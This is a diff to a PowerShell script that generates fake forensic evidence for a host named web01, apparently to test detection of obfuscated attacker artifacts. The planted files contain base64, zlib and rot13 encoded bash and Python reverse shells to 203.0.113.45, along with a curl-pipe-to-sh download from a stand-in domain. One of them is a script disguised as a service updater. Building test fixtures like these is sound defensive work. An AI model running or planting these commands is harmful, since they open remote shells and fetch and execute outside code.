@@ -398,6 +398,33 @@ function New-Collection([string]$name, [string]$host_, [string]$day) {
     Write-LfFile "$root\system\hidden_files.txt" @('/tmp/.x.sh', '/etc/.pwd.lock', '/tmp/.X0-lock')
     Write-LfFile "$root\system\hidden_directories.txt" @('/tmp/.X11-unix', '/tmp/.ICE-unix')
 
+    # Encoded commands and scripts (web01): decoded statically by the analysis, never run.
+    # The payloads are built from pieces at run time.
+    if ($host_ -eq 'web01') {
+        $b64 = { param($t) [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($t)) }
+        $rs = 'bash -i >& /dev/' + 'tcp/203.0.113.45/4445 0>&1'
+        $py = 'import socket,os;s=socket.socket();s.connect(("203.0.113.45",4446));' + 'os.dup2(s.fileno(),0);os.system("id")'
+        $ms = New-Object IO.MemoryStream
+        $z = New-Object IO.Compression.ZLibStream($ms, [IO.Compression.CompressionMode]::Compress)
+        $pb = [Text.Encoding]::UTF8.GetBytes($py); $z.Write($pb, 0, $pb.Length); $z.Close()
+        $pyz = [Convert]::ToBase64String($ms.ToArray())
+        Write-LfFile "$sys\home\ops\.bash_history" @(
+            'ls -la'
+            "python3 -c `"import base64,zlib;exec(zlib.decompress(base64.b64decode('$pyz')))`""
+        )
+        Write-LfFile "$sys\tmp\.update.sh" @(
+            '#!/bin/bash'
+            '# keeps the service up to date'
+            "echo $(& $b64 $rs) | base64 -d | bash"
+        )
+        # rot13 of: import os;os.system("curl http://dl.badcdn.example/k.sh|sh")
+        Write-LfFile "$sys\tmp\run.py" @(
+            'import codecs'
+            'exec(codecs.decode(''vzcbeg bf;bf.flfgrz("phey uggc://qy.onqpqa.rknzcyr/x.fu|fu")'',''rot13''))'
+        )
+        Write-LfFile "$sys\tmp\notes.txt" @('nothing to see here')
+    }
+
     # file01: userland rootkit. The preload line is only visible in UAC's raw
     # disk read (chkrootkit/), a UID 0 backdoor account, and the miner binary
     # was deleted from disk while running (UAC recovered it).
